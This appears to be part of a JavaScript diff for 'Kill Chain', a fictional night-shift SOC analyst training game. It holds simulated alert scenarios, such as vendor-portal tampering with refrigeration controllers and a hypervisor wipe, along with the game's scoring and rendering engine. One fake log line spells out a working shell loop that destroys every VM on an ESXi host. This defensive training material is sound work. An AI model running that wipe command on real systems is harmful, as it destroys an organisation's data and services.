+     ev:[[0,'TreasuryNet',R`payment PAY-99141 amount=€2,800,000 payee="Marlin Freight Services GmbH" created_by=c.mendes approved_by=a.lund src=10.20.6.12 release=immediate`,1]],
+     hint:'Too late.',
+     explain:'The wire left. It started with a vendor\u2019s remote-access tool.',
+     lose:'€2.8M went by wire to "Marlin Freight Services GmbH" and had passed through four banks by sunrise. The way in was the MSP\u2019s remote-access tool, the same service-provider route behind this month\u2019s headline bank fraud.'}
+   ]},
+  {name:'Side incident: data theft through the MSP tool', main:false,
+   steps:[
+    {id:'n3s1',t:128,stage:'Collection',sev:'Medium',src:'LinkDesk',title:'Bulk file transfer through LinkDesk',
+     desc:'A technician account downloaded thousands of files from the finance share.',
+     req:['vendor:LinkDesk'],adds:['host:FS-02'],
+     ev:[[0,'LinkDesk',R`file_transfer host=FS-02 tech=jcarver direction=download files=3,412 path=\\FS-02\Finance\Contracts size=1.9GB ext=ToolboxPlus`,1]],
+     hint:'Same technician account as the treasury session.',
+     explain:'Real attack: data theft for a second extortion lever. Suspend LinkDesk and isolate FS-02.'},
+    {id:'n3s2',t:196,stage:'Exfiltration',sev:'High',src:'Firewall',title:'1.9 GB outbound to the LinkDesk relay',
+     desc:'A large outbound transfer from the file server to the remote-access relay.',
+     req:['vendor:LinkDesk','host:FS-02'],adds:[],
+     ev:[[0,'Firewall',R`host=FS-02 dst=193.32.162.80:443 bytes_out=1.9GB app=LinkDesk`,1]],
+     hint:'Where is 193.32.162.80 showing up tonight?',
+     explain:'Real attack. The contracts have left the building. Block 193.32.162.80.'}
+   ]}
+ ]
+},
+/* --------------------------------- NIGHT 4 --------------------------------- */
+{
+ id:'n4', num:4, name:'Cold Chain',
+ tag:'Freezers full of pharma. A vendor portal with remote control. A flat network to the hypervisors.',
+ based:'The October–November 2026 attacks on refrigeration controllers at French supermarkets and the French blood service, which arrived through an equipment provider, and the overnight wipe of Beget\u2019s management layer that destroyed cloud data and backups.',
+ brief:'Harborline\u2019s Wilmington Cold Hub stores pharma and frozen food for clients. Its refrigeration controllers are managed remotely by the vendor Frostline Controls. Behind them, one hypervisor cluster runs the warehouse system, the OT historian and the backups. Your final night is IT, OT and physical all at once.',
+ intel:[
+  'CISA and the FBI warned this month about global targeting of refrigeration controllers, often through vendor portals.',
+  'An overnight attack on a hosting provider reached its management layer and wiped VMs and backups.',
+  'Tonight: a Frostline firmware job on RC-12, RC-15 down for maintenance, pharma lot PH-4471 arriving at 01:30.'
+ ],
+ ents:{
+  'vendor:FrostlinePortal':['Frostline Controls cloud portal · remote access to all refrigeration controllers · suspending stops vendor monitoring',150],
+  'device:RC-07':['Refrigeration controller · Freezer zone A (pharma, −20°C)',120],
+  'device:RC-BANK-A':['Controller bank RC-01…RC-06 · Freezer zone B (frozen food, −22°C)',150],
+  'device:RC-12':['Refrigeration controller · chill dock (+4°C)',60],
+  'device:RC-15':['Refrigeration controller · blast freezer (offline for maintenance)',20],
+  'host:OT-JUMP-01':['OT jump host · bridges IT and the controller network · 10.60.0.5',200],
+  'host:HV-MGMT':['Hypervisor management · runs the warehouse system, OT historian and backup VMs · 10.60.1.2',600],
+  'host:BKP-02':['Backup appliance · cold hub VM backups · 10.60.1.9',300],
+  'host:WS-IT-07':['Workstation · IT Ops · v.okafor · 10.20.3.21',50],
+  'user:frostline_svc':['Shared vendor account · Frostline Controls · same password on the portal and the OT VPN',80],
+  'user:frost.tech2':['Frostline field technician (named account, MFA)',30],
+  'user:v.okafor':['Victor Okafor · Infrastructure, on call tonight',60],
+  'user:s.kim':['Sam Kim · Warehouse night supervisor',30],
+  'ip:176.111.174.26':['External · VPS · no history',0]
+ },
+ alias:{'10.60.0.5':'host:OT-JUMP-01','10.60.1.2':'host:HV-MGMT','10.60.1.9':'host:BKP-02','10.20.3.21':'host:WS-IT-07'},
+ bg:[
+  [0.5,'ITSM',R`CHG-2501 approved: Frostline firmware update on RC-12 tonight 23:20–00:00, by frost.tech2.`],
+  [1,'ITSM',R`CHG-2507: RC-15 (blast freezer) powered down for compressor maintenance until 06:00.`],
+  [1.5,'Facilities',R`night supervisor s.kim on site. Inbound pharma lot PH-4471 arriving 01:30 at dock 4.`],
+  [2,'Veeam',R`BKP-02 policy: retention 14 restore points, auto-prune nightly at 01:00.`],
+  [2.5,'PagerDuty',R`On call (infrastructure): v.okafor.`],
+  [110,'PagerDuty',R`INC-5530 triggered: HV-MGMT datastore latency warning. Acknowledged by v.okafor.`],
+  [150,'WMS',R`pharma lot PH-4471 received and put away in Freezer zone A (RC-07). Supervisor s.kim.`],
+  [199,'WMS',R`dock 4 door open 14 min (loading outbound chill lot) supervisor=s.kim`]
+ ],
+ noise:[
+  {id:'n4a',t:24,sev:'Medium',src:'OT',title:'Vendor portal session to a refrigeration controller',
+   desc:'Frostline opened a remote session to a controller at night.',
+   ev:[[24,'FrostlinePortal',R`login user=frost.tech2 device=RC-12 mfa=yes ticket=CHG-2501`,1],
+       [29,'FrostlinePortal',R`firmware_update device=RC-12 from=4.2.1 to=4.2.3 user=frost.tech2 result=ok`]],
+   hint:'There\u2019s a change ticket for this. Do the device and the user match?',
+   explain:'False positive. The approved firmware job (CHG-2501): named technician, MFA, right device, right window.'},
+  {id:'n4b',t:70,sev:'Medium',src:'Facilities',title:'Door forced open: dock 4 side door',
+   desc:'The badge system reports a forced door.',
+   ev:[[70,'Badge',R`door=DOCK4-SIDE status=forced_open`,1],
+       [72,'Facilities',R`guard note: pallet jack clipped the side door. s.kim informed, door re-secured, maintenance ticket raised.`]],
+   hint:'Physical alerts have physical explanations. Check the facilities notes.',
+   explain:'False positive. A pallet jack hit the door, and the supervisor and the guard handled it.'},
+  {id:'n4c',t:116,sev:'High',src:'Infrastructure',title:'Hypervisor admin login at night',
+   desc:'Someone logged in to the hypervisor management plane after hours.',
+   ev:[[116,'HV-MGMT',R`login user=v.okafor src=10.20.3.21 method=sso+mfa ref=INC-5530`,1]],
+   hint:'Who is on call, from which machine, and why?',
+   explain:'False positive. The on-call engineer, signing in with SSO and MFA from the IT workstation, working INC-5530. Keep it as the baseline for comparison.'},
+  {id:'n4d',t:121,sev:'Medium',src:'Backup',title:'Restore points deleted',
+   desc:'Backup restore points were removed from the backup appliance.',
+   ev:[[121,'Veeam',R`BKP-02 retention prune restore_points=3 jobs=ColdHub-Daily user=system policy=14-day`,1]],
+   hint:'What\u2019s the retention policy, and when does it run?',
+   explain:'False positive. The nightly 01:00 retention prune of the three oldest points, run by the system, as per policy.'},
+  {id:'n4e',t:208,sev:'Medium',src:'Sensor',title:'Temperature spike: chill dock at +11°C',
+   desc:'An independent probe shows the chill dock well above its +4°C setpoint.',
+   ev:[[208,'IoT probe',R`zone=ChillDock temp=+11.2°C setpoint=+4°C controller=RC-12 trend=falling`,1]],
+   hint:'What was happening at dock 4 a few minutes ago?',
+   explain:'False positive. The dock door was open for 14 minutes during loading, and the temperature is already falling.'},
+  {id:'n4f',t:300,sev:'Low',src:'OT',title:'Controller offline: RC-15',
+   desc:'A refrigeration controller stopped reporting.',
+   ev:[[300,'OT',R`device=RC-15 status=offline last_seen=22:58`,1]],
+   hint:'Check the change calendar.',
+   explain:'False positive. It\u2019s planned maintenance (CHG-2507).'}
+ ],
+ chains:[
+  {name:'Main intrusion: vendor portal → hypervisor wipe', main:true, delay:{ent:'ip:176.111.174.26',mins:40},
+   steps:[
+    {id:'n4c1',t:14,stage:'Initial access (vendor portal)',sev:'Low',src:'OT',title:'Vendor portal session to a pharma freezer controller',
+     desc:'The shared Frostline service account opened a portal session to RC-07.',
+     req:[],adds:['vendor:FrostlinePortal','user:frostline_svc','ip:176.111.174.26'],
+     ev:[[0,'FrostlinePortal',R`login user=frostline_svc device=RC-07 src=176.111.174.26 mfa=no ticket=none`,1],
+         [1,'FrostlinePortal',R`read_config device=RC-07 user=frostline_svc sections=defrost,alarms,network`]],
+     hint:'There\u2019s a legitimate Frostline job tonight. Is this it? Check the device, the user and the source.',
+     explain:'Real attack. The approved job is on RC-12, done by frost.tech2 with MFA. This is the shared frostline_svc account on the pharma freezer, from an unknown VPS, with no ticket. The vendor\u2019s portal is the route in, like this fall\u2019s refrigeration attacks. Suspend the portal, disable frostline_svc and block the IP.'},
+    {id:'n4c2',skip:true,t:48,stage:'Tampering',sev:'Medium',src:'OT',title:'Defrost cycle changed on RC-07',
+     desc:'The defrost interval on the pharma freezer was changed from every 8 hours to every 20 minutes.',
+     req:['vendor:FrostlinePortal'],adds:['device:RC-07'],
+     ev:[[0,'FrostlinePortal',R`write device=RC-07 param=defrost_interval old=8h new=20m user=frostline_svc`,1]],
+     hint:'What does constant defrosting do to a freezer?',
+     explain:'Real attack. Constant defrosting slowly warms the freezer without tripping anything obvious. Lock RC-07 to local control.'},
+    {id:'n4c3',skip:true,t:88,stage:'Alarm suppression',sev:'High',src:'OT',title:'High-temperature alarm thresholds raised on six controllers',
+     desc:'The high-temperature alarm on the zone B controller bank was raised above freezing.',
+     req:['vendor:FrostlinePortal'],adds:['device:RC-BANK-A'],
+     ev:[[0,'FrostlinePortal',R`write devices=RC-BANK-A (RC-01…RC-06) param=high_temp_alarm old=-15°C new=+10°C user=frostline_svc`,1]],
+     hint:'A freezer alarm set at +10°C will never go off.',
+     explain:'Real attack. Raising the alarm thresholds blinds the site, as in the blood-service incident. Lock RC-BANK-A to local control.'},
+    {id:'n4c4',t:136,stage:'Pivot to IT',sev:'High',src:'Identity',title:'Vendor account logged in to the OT jump host',
+     desc:'The shared Frostline account was used to RDP into the OT jump host through the vendor VPN.',
+     req:['user:frostline_svc'],adds:['host:OT-JUMP-01'],
+     ev:[[0,'Win 4624',R`host=OT-JUMP-01 type=10 (RDP) account=HARBORLINE\frostline_svc src=176.111.174.26 via=vendor-VPN`,1]],
+     hint:'Suspending the portal doesn\u2019t stop a password that works on the VPN as well.',
+     explain:'Real attack. The shared vendor password was reused on the jump host. Suspending the portal didn\u2019t touch this route. Disable frostline_svc and isolate OT-JUMP-01.'},
+    {id:'n4c5',t:184,stage:'Control plane access',sev:'Critical',src:'Infrastructure',title:'Hypervisor management login from the OT jump host',
+     desc:'root logged in to hypervisor management from the OT network with a password.',
+     req:['host:OT-JUMP-01'],adds:['host:HV-MGMT'],
+     ev:[[0,'HV-MGMT',R`login user=root src=10.60.0.5 method=password result=success`,1],
+         [1,'HV-MGMT',R`ssh service enabled by root; lockdown mode disabled`,1]],
+     hint:'Compare this with v.okafor\u2019s login for INC-5530.',
+     explain:'Real attack. With a flat network, the jump host could reach the hypervisors. A local root password login from OT isn\u2019t v.okafor. Isolate HV-MGMT now, even though it hurts.'},
+    {id:'n4c6',t:224,stage:'Destroying recovery',sev:'Critical',src:'Backup',title:'All backups and snapshots being deleted',
+     desc:'Every restore point and snapshot for the cold hub is being removed.',
+     req:['host:HV-MGMT'],adds:[],
+     ev:[[0,'Veeam',R`BKP-02 api delete restore_points=ALL jobs=ColdHub-* user=root src=10.60.1.2`,1],
+         [0.5,'HV-MGMT',R`snapshots removed=38 user=root`,1]],
+     hint:'Compare it with the 01:00 prune.',
+     explain:'Real attack. Attackers delete the backups before they wipe. This is the last warning.'},
+    {id:'n4c7',t:258,stage:'Wipe',sev:'Critical',src:'Infrastructure',title:'Mass VM wipe on the hypervisor cluster',fatal:true,
+     desc:'Wiping scripts are running across every VM on the cluster.',
+     req:['host:HV-MGMT'],adds:[],
+     ev:[[0,'HV-MGMT',R`shell user=root cmd="for vm in $(vim-cmd vmsvc/getallvms | awk 'NR>1{print $1}'); do vim-cmd vmsvc/destroy $vm; done"`,1]],
+     hint:'Too late.',
+     explain:'The management layer fell, and everything on it went with it.',
+     lose:'Wiping scripts on HV-MGMT destroyed every VM: the warehouse system, the OT historian and the backups. It\u2019s the same overnight management-layer wipe that hit a hosting provider this month, and meanwhile the freezers drift warm with nobody watching.'}
+   ]},
+  {name:'Side incident: freezer zone B warming', main:false,
+   steps:[
+    {id:'n4s1',t:196,stage:'Physical impact (zone B)',sev:'High',src:'Sensor',title:'Independent probe: freezer zone B at −9°C (setpoint −22°C)',
+     desc:'A separate IoT probe shows zone B warming fast, but the controllers raised no alarm.',
+     req:['device:RC-BANK-A'],adds:[],
+     ev:[[0,'IoT probe',R`zone=B temp=-9.1°C setpoint=-22°C trend=+0.6°C/10min controller_alarm=none (RC-BANK-A)`,1]],
+     hint:'Why are the controllers silent?',
+     explain:'Real attack. The controllers stayed quiet because their alarm thresholds had been raised. The independent probe shows what\u2019s really happening. Lock RC-BANK-A to local control so s.kim can reset it on site.'}
+   ]},
+  {name:'Side incident: pharma lot at risk', main:false,
+   steps:[
+    {id:'n4s2',t:246,stage:'Physical impact (pharma)',sev:'Critical',src:'Sensor',title:'Pharma freezer zone A at −11°C: lot PH-4471 at risk',
+     desc:'The pharma zone has warmed nine degrees in two hours.',
+     req:['device:RC-07'],adds:[],
+     ev:[[0,'IoT probe',R`zone=A temp=-11.4°C setpoint=-20°C lot=PH-4471 excursion_limit=-15°C controller=RC-07`,1]],
+     hint:'Which controller has the odd defrost setting?',
+     explain:'Real attack. The 20-minute defrost cycle has pushed pharma lot PH-4471 past its excursion limit. Locking RC-07 earlier would have prevented it.'}
+   ]}
+ ]
+}
+];
+
+/* ============================== ENGINE ============================== */
+
+const KIND = {
+ host:{name:'Host',pl:'Hosts',on:'Online',off:'Isolated',act:'Isolate host',undo:'Release isolation',verb:'isolate'},
+ user:{name:'Account',pl:'Accounts',on:'Enabled',off:'Disabled',act:'Disable account + revoke sessions',undo:'Re-enable account',verb:'disable'},
+ ip:{name:'IP address',pl:'IP addresses',on:'Allowed',off:'Blocked',act:'Block at firewall',undo:'Unblock',verb:'block'},
+ domain:{name:'Domain',pl:'Domains',on:'Allowed',off:'Blocked',act:'Block domain',undo:'Unblock',verb:'block'},
+ key:{name:'Credential',pl:'Credentials',on:'Valid',off:'Revoked',act:'Revoke credential',undo:'Reissue',verb:'revoke'},
+ vendor:{name:'Third-party access',pl:'Third-party access',on:'Connected',off:'Suspended',act:'Suspend access',undo:'Restore access',verb:'suspend'},
+ device:{name:'OT device',pl:'OT devices',on:'Remote control',off:'Local only',act:'Lock to local control',undo:'Restore remote control',verb:'lock'}
+};
+const RANKS = ['Tier 1 Analyst (probation)','Tier 1 Analyst','Tier 2 Analyst','Threat Hunter','SOC Lead'];
+const SEV = {Critical:0,High:1,Medium:2,Low:3};
+const SHIFT = 360, SLA = 20, TICK = 250, SPM = 1.5;
+
+const $ = s => document.querySelector(s);
+const app = $('#app');
+const esc = s => String(s).replace(/[&<>"]/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;'}[c]));
+const pad = n => String(n).padStart(2,'0');
+function clock(t, sec){ let s = Math.round((23*60 + t)*60); s = ((s%86400)+86400)%86400; return pad(Math.floor(s/3600))+':'+pad(Math.floor(s%3600/60))+(sec?':'+pad(s%60):''); }
+
+/* storage (best-effort) */
+const STORE_KEY = 'killchain.v1';
+let STORAGE_OK = true;
+let PROG = {unlocked:1,best:{}};
+try { const raw = localStorage.getItem(STORE_KEY); if (raw) PROG = Object.assign(PROG, JSON.parse(raw)); localStorage.setItem('_kc','1'); localStorage.removeItem('_kc'); } catch(e){ STORAGE_OK = false; PROG.unlocked = 99; }
+function saveProg(){ try { localStorage.setItem(STORE_KEY, JSON.stringify(PROG)); } catch(e){} }
+
+let SC = null, S = null, ENTS = {}, LAB = {}, ENTRE = /$^/g, LOOP = null, TT = null;
+
+function buildEnts(sc){
+ ENTS = {}; LAB = {};
+ for (const id in sc.ents){ const [info,cost] = sc.ents[id]; const i = id.indexOf(':'); const label = id.slice(i+1); ENTS[id] = {id,kind:id.slice(0,i),label,info,cost}; LAB[label] = id; }
+ for (const a in sc.alias) LAB[a] = sc.alias[a];
+ const keys = Object.keys(LAB).sort((a,b)=>b.length-a.length).map(k=>k.replace(/[.*+?^${}()|[\]\\]/g,'\\$&'));
+ ENTRE = new RegExp('(?<![\\w.\\-])('+keys.join('|')+')(?![\\w\\-])','g');
+}
+const extract = text => [...new Set([...text.matchAll(ENTRE)].map(m=>LAB[m[1]]))];
+function hl(text){ return esc(text).replace(ENTRE, m => { const id = LAB[m]; const e = ENTS[id]; return `<span class="ent k-${e.kind}${S && S.contained.has(id)?' off':''}" data-ent="${id}">${m}</span>`; }); }
+
+const active = id => S.footholds.has(id) && !S.contained.has(id);
+const reqOk = req => (req||[]).every(r => Array.isArray(r) ? r.some(active) : active(r));
+
+function startGame(id){
+ SC = SCN.find(x=>x.id===id); buildEnts(SC);
+ S = {now:0,speed:1,over:false,endReason:null,alerts:[],events:[],footholds:new Set(),contained:new Map(),everContained:new Set(),
+      chains:SC.chains.map(c=>({def:c,ptr:0,delay:0,stopped:false,stoppedAt:null,fired:[],skipped:[],delayApplied:false})),
+      noiseFired:new Set(),noiseEv:{},tab:'queue',stack:[],search:'',hints:0,armed:null,ver:0,lastBig:'',lastMin:-1,breach:null,result:null};
+ SC.bg.forEach(b=>pushEv(b[0],b[1],b[2]));
+ SC.noise.forEach(n=>{ S.noiseEv[n.id] = n.ev.map(e=>pushEv(e[0],e[1],e[2],e[3])); });
+ renderGame(); process(); refresh(true); startLoop();
+}
+function pushEv(t,src,text,trig){ const e = {t,src,text,trig:!!trig,ents:extract(text),seq:S.events.length}; S.events.push(e); return e; }
+
+function startLoop(){ stopLoop(); LOOP = setInterval(tick, TICK); }
+function stopLoop(){ if (LOOP){ clearInterval(LOOP); LOOP = null; } }
+function tick(){
+ if (!S || S.over || !S.speed) return;
+ S.now = Math.min(SHIFT, S.now + S.speed*(TICK/1000)/SPM);
+ process();
+ if (S.over) return;
+ if (S.now >= SHIFT){ endShift('time'); return; }
+ refresh();
+}
+function refresh(force){
+ const c = $('#clk'); if (!c) return;
+ c.textContent = clock(S.now);
+ const vis = S.events.filter(e=>e.t<=S.now).length;
+ const big = vis+'|'+S.alerts.length+'|'+S.ver;
+ if (force || big !== S.lastBig){ S.lastBig = big; renderStrip(); renderTabs(); renderView(); renderSheet(); }
+ else if (S.tab==='queue' && Math.floor(S.now) !== S.lastMin) renderView();
+ S.lastMin = Math.floor(S.now);
+}
+
+function process(){
+ for (const n of SC.noise){ if (!S.noiseFired.has(n.id) && n.t <= S.now){ S.noiseFired.add(n.id); addAlert(n,'fp',n.t,S.noiseEv[n.id].filter(e=>e.trig)); } }
+ for (const ch of S.chains){
+  while (!ch.stopped && ch.ptr < ch.def.steps.length){
+   const st = ch.def.steps[ch.ptr], due = st.t + ch.delay;
+   if (due > S.now) break;
+   if (!reqOk(st.req)){ if (st.skip){ ch.skipped.push(st.id); ch.ptr++; continue; } ch.stopped = true; ch.stoppedAt = st.id; break; }
+   const ev = st.ev.map(e=>pushEv(due+e[0],e[1],e[2],e[3]));
+   (st.adds||[]).forEach(a=>S.footholds.add(a));
+   ch.fired.push({id:st.id,t:due}); ch.ptr++;
+   addAlert(st,'tp',due,ev.filter(e=>e.trig));
+   if (st.fatal){ triggerBreach(st,due); return; }
+  }
+ }
+}
+function addAlert(def,truth,t,ev){
+ S.alerts.push({id:def.id,def,truth,arrived:t,status:'open',verdict:null,closedAt:null,firstClosedAt:null,ev,hinted:false,seen:false});
+ S.ver++;
+ toast(def.sev+' · '+def.title, def.sev);
+ try { if (navigator.vibrate) navigator.vibrate(def.sev==='Critical'?[60,40,60]:25); } catch(e){}
+}
+function toggleContain(id){
+ const e = ENTS[id], k = KIND[e.kind];
+ if (S.contained.has(id)){ S.contained.delete(id); pushEv(S.now,'SOAR',`action=release target=${e.label} type=${e.kind} analyst=you`); toast(k.undo+': '+e.label); }
+ else {
+  S.contained.set(id,S.now); S.everContained.add(id);
+  pushEv(S.now,'SOAR',`action=${k.verb} target=${e.label} type=${e.kind} analyst=you result=success`);
+  toast(k.off+': '+e.label);
+  for (const ch of S.chains){ const d = ch.def.delay; if (d && d.ent===id && !ch.delayApplied && !ch.stopped && ch.fired.length && ch.ptr < ch.def.steps.length){ ch.delay += d.mins; ch.delayApplied = true; } }
+ }
+ S.ver++; refresh(true);
+}
+function triggerBreach(st,t){
+ S.breach = {st,t};
+ endShift('breach');
+ refresh(true);
+ dialog(`<div class="breach"><div class="bx">⚠</div><h3>${esc(st.title)}</h3><p>${esc(st.lose)}</p><button class="primary" data-act="debrief">See debrief</button></div>`);
+}
+function resolveChains(){
+ for (const ch of S.chains){
+  if (!ch.stopped && ch.ptr < ch.def.steps.length && ch.fired.length){ const st = ch.def.steps[ch.ptr]; if (!reqOk(st.req)){ ch.stopped = true; ch.stoppedAt = st.id; } }
+  if (!ch.stopped && ch.ptr < ch.def.steps.length && !ch.fired.length){ const st = ch.def.steps[ch.ptr]; if ((st.req||[]).length && !reqOk(st.req)){ ch.stopped = true; ch.stoppedAt = st.id; } }
+ }
+}
+function endShift(reason){
+ if (S.endReason) return;
+ S.over = true; S.endReason = reason; S.stack = S.stack.filter(x=>x.type==='alert'); stopLoop();
+ resolveChains(); S.result = computeScore();
+ const best = PROG.best[SC.id];
+ if (!best || S.result.total > best.score) PROG.best[SC.id] = {score:S.result.total, grade:S.result.grade};
+ PROG.unlocked = Math.max(PROG.unlocked, SC.num+1); saveProg();
+ if (reason !== 'breach') renderDebrief();
+}
+
+function computeScore(){
+ const lines = []; let total = 0;
+ const add = (label,pts) => { lines.push({label,pts}); total += pts; };
+ let tri = 0, ok = 0;
+ for (const a of S.alerts){
+  const tp = a.truth==='tp'; let pts;
+  if (a.def.fatal){ a.result='fatal'; a.pts=0; continue; }
+  if (a.status !== 'closed'){ pts = tp?-100:-20; a.result='open'; }
+  else if ((a.verdict==='mal')===tp){ pts = tp?100:60; if (a.firstClosedAt - a.arrived <= SLA) pts += tp?30:20; a.result='ok'; ok++; }
+  else { pts = tp?-150:-40; a.result='wrong'; }
+  a.pts = pts; tri += pts;
+ }
+ add(`Alert triage (${ok}/${S.alerts.filter(a=>!a.def.fatal).length} correct)`, tri);
+ const fh = [...S.footholds], cont = fh.filter(f=>S.contained.has(f)), live = fh.filter(f=>!S.contained.has(f));
+ if (cont.length) add(`Compromised items contained (${cont.length})`, cont.length*100);
+ if (live.length) add(`Compromised items still live (${live.length})`, -live.length*100);
+ const coll = [...S.everContained].filter(id=>!S.footholds.has(id) && ENTS[id].cost>0);
+ const collPts = coll.reduce((s,id)=>s+ENTS[id].cost,0);
+ if (collPts) add(`Business disruption (${coll.length} innocent item${coll.length>1?'s':''} contained)`, -collPts);
+ if (S.hints) add(`Senior analyst hints (${S.hints})`, -50*S.hints);
+ const main = S.chains.find(c=>c.def.main), N = main.def.steps.length;
+ let oc, headline, summary, cap = null;
+ if (S.breach){ add('Breach', -1000); oc='bad'; headline='Breach: '+S.breach.st.stage; summary=S.breach.st.lose; }
+ else if (main.stopped){
+  add(`Main attack stopped at stage ${main.def.steps.findIndex(x=>x.id===main.stoppedAt)+1} of ${N}`, 120*(N-main.fired.length));
+  if (!live.length){ oc='good'; headline='Attacker evicted'; summary=`You broke the kill chain after ${main.fired.length} of ${N} stages and contained everything the attacker touched.`; }
+  else { oc='mid'; headline='Attack stalled, not cleaned up'; cap='B'; summary=`The attacker lost their path forward, but ${live.length} compromised item${live.length>1?'s were':' was'} still live at handoff: ${live.map(i=>ENTS[i].label).join(', ')}.`; }
+ } else if (!main.fired.length){ add('Handed off before the attacker showed up', -300); oc='mid'; cap='D'; headline='Handed off early'; summary='You left before the attack began. The day shift inherits all of it.'; }
+ else { add('Attacker still active at handoff', -500); oc='bad'; cap='D'; headline='Attacker still inside'; summary=`At handoff the attacker could still move on to "${main.def.steps[main.ptr].stage}". The day shift walks into an active incident.`; }
+ for (const ch of S.chains.filter(c=>!c.def.main)){
+  const L = ch.def.steps.length;
+  if (ch.stopped) add(`${ch.def.name.replace('Side incident: ','Side incident prevented: ')}`, 150*(L-ch.fired.length));
+  else if (ch.fired.length===L) add(`${ch.def.name.replace('Side incident: ','Side incident succeeded: ')}`, -150);
+  else if (ch.fired.length) add(`${ch.def.name.replace('Side incident: ','Side incident still running: ')}`, -150);
+ }
+ const ms = SC.chains.find(c=>c.main);
+ let par = 120*(ms.steps.length-1) + 100*ms.steps[0].adds.length + 130 + 80*SC.noise.length;
+ for (const c of SC.chains.filter(c=>!c.main)){ par += c.steps[0].req.length ? 150*c.steps.length : 150*(c.steps.length-1) + 130 + 100*c.steps[0].adds.length; }
+ const pct = Math.max(0, Math.min(100, Math.round(100*total/par)));
+ let grade = pct>=90?'S':pct>=75?'A':pct>=60?'B':pct>=45?'C':pct>=25?'D':'F';
+ const order = 'SABCDF';
+ if (cap && order.indexOf(grade) < order.indexOf(cap)) grade = cap;
+ if (S.breach) grade = 'F';
+ return {lines,total,pct,grade,oc,headline,summary,coll,cont,live};
+}
+
+/* ============================== RENDER ============================== */
+
+function renderMenu(){
+ stopLoop(); S = null;
+ const done = SCN.filter(s=>PROG.best[s.id] && 'SABC'.includes(PROG.best[s.id].grade)).length;
+ app.innerHTML = `<div class="scr menu">
+  <div class="hero"><div class="eyebrow">HARBORLINE FREIGHT · SECURITY OPERATIONS</div>
+   <h1>KILL<span>CHAIN</span></h1>
+   <p class="sub">A night-shift SOC analyst sim. Triage the noise, pivot through the logs, and break the attacker\u2019s chain before it reaches the crown jewels.</p></div>
+  <div class="rank"><span>Rank</span><b>${RANKS[Math.min(done,RANKS.length-1)]}</b></div>
+  <div class="nights">${SCN.map(s=>{ const locked = s.num > PROG.unlocked; const b = PROG.best[s.id];
+    return `<button class="night ${locked?'locked':''}" data-act="${locked?'':'brief'}" data-id="${s.id}">
+     <div class="nn">NIGHT ${s.num}</div><div class="nt">${esc(s.name)}</div><div class="ng">${esc(s.tag)}</div>
+     ${b?`<div class="best g-${b.grade}">${b.grade}<small>${b.score}</small></div>`:''}
+     ${locked?`<div class="lock">🔒 Finish night ${s.num-1} to unlock</div>`:''}</button>`; }).join('')}</div>
+  <p class="foot">Harborline Freight and everyone in it are fictional. Each night\u2019s attack chain is modeled on real incidents from October–November 2026.${STORAGE_OK?'':' (Progress can\u2019t be saved in this browser, so every night is unlocked.)'}</p></div>`;
+}
+function renderBrief(id){
+ stopLoop(); S = null;
+ const s = SCN.find(x=>x.id===id);
+ app.innerHTML = `<div class="scr brief"><button class="back" data-act="menu">‹ All nights</button>
+  <div class="nn">NIGHT ${s.num} · SHIFT 23:00–05:00</div><h2>${esc(s.name)}</h2><p class="lead">${esc(s.brief)}</p>
+  <div class="card"><h4>Threat intel & handover</h4><ul>${s.intel.map(i=>`<li>${esc(i)}</li>`).join('')}</ul></div>
+  <details class="card" ${s.num===1?'open':''}><summary>How to play</summary><ol>${HOWTO.map(h=>`<li>${h}</li>`).join('')}</ol></details>
+  <div class="based"><b>Based on:</b> ${esc(s.based)}</div>
+  <button class="primary" data-act="start" data-id="${s.id}">Start shift</button></div>`;
+}
+function renderGame(){
+ app.innerHTML = `<header class="top"><div class="brand"><b>KILL CHAIN</b><span>Night ${SC.num} · ${esc(SC.name)}</span></div><div class="clk" id="clk">${clock(S.now)}</div><div class="spd" id="spd"></div></header>
+  <div class="strip" id="strip"></div><main id="view"></main><nav class="tabs" id="tabs"></nav>
+  <div id="sheet" class="sheet hidden"></div><div id="toast"></div><div id="dlg"></div>`;
+ renderSpeed();
+}
+function renderSpeed(){ const sp = $('#spd'); if (!sp) return; sp.innerHTML = [0,1,2,4].map(s=>`<button data-act="speed" data-s="${s}" class="${S.speed===s?'on':''}">${s?s+'×':'❚❚'}</button>`).join(''); $('.top').classList.toggle('paused',!S.speed); }
+function renderStrip(){ const el = $('#strip'); if (!el) return; const open = S.alerts.filter(a=>a.status==='open').length;
+ el.innerHTML = `<span><b>${open}</b> open</span><span><b>${S.contained.size}</b> contained</span><span class="grow"></span>${S.over?`<button class="handoff" data-act="debrief">Debrief</button>`:`<button class="handoff" data-act="handoff">Hand off</button>`}`; }
+function renderTabs(){ const el = $('#tabs'); if (!el) return; const open = S.alerts.filter(a=>a.status==='open').length;
+ el.innerHTML = [['queue','Queue',open],['logs','Logs',0],['resp','Response',0]].map(([k,l,n])=>`<button data-act="tab" data-t="${k}" class="${S.tab===k?'on':''}">${l}${n?`<i>${n}</i>`:''}</button>`).join(''); }
+function renderView(){
+ const v = $('#view'); if (!v) return; const st = v.scrollTop;
+ if (S.tab==='logs'){
+  if (v.dataset.tab!=='logs'){ v.dataset.tab='logs'; v.innerHTML = `<div class="search"><input id="logq" type="search" placeholder="Search: host, user, IP, event ID…" autocomplete="off" autocapitalize="off" spellcheck="false" value="${esc(S.search)}"></div><div id="logres"></div>`; $('#logq').addEventListener('input',e=>{ S.search = e.target.value; renderLogRes(); }); }
+  renderLogRes();
+ } else { v.dataset.tab = S.tab; v.innerHTML = S.tab==='queue' ? queueHTML() : respHTML(); }
+ v.scrollTop = st;
+}
+function queueHTML(){
+ if (!S.alerts.length) return `<div class="empty"><div class="pulse"></div><p>Quiet so far. Alerts will land here.</p><p class="mu">Use the time to read the change calendar in Logs.</p></div>`;
+ const open = S.alerts.filter(a=>a.status==='open').sort((a,b)=>SEV[a.def.sev]-SEV[b.def.sev]||a.arrived-b.arrived);
+ const closed = S.alerts.filter(a=>a.status!=='open').sort((a,b)=>b.closedAt-a.closedAt);
+ return (open.length ? `<h5 class="sec">Open · ${open.length}</h5>`+open.map(cardHTML).join('') : `<div class="allclear">Queue clear. Keep an eye on the logs. Evidence keeps arriving.</div>`)
+  + (closed.length ? `<h5 class="sec">Closed · ${closed.length}</h5>`+closed.map(cardHTML).join('') : '');
+}
+function cardHTML(a){
+ const age = Math.floor(S.now - a.arrived), late = a.status==='open' && age >= SLA && !S.over;
